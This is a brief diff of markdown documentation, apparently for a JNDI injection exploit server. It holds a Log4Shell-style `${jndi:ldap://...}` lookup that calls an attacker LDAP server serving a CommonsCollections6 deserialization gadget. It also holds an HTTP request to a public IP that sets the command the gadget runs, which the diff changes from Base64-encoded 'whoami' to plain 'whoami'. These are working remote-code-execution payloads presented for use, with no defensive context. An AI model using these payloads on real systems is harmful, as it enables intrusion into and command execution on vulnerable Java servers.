@@ -42,7 +42,7 @@ ${jndi:ldap://127.0.0.1:1389/Deserialization/CommonsCollections6/sethttp}
 ```
 
 ```shell
-http://111.229.10.212:3456/setPathAlias?a=Deserialization/CommonsCollections6/command/Base64/d2hvYW1p
+http://111.229.10.212:3456/setPathAlias?a=whoami
 ```
 
 ![](https://gallery-1304405887.cos.ap-nanjing.myqcloud.com/markdown%E5%BE%AE%E4%BF%A1%E6%88%AA%E5%9B%BE_20230705100008.png)
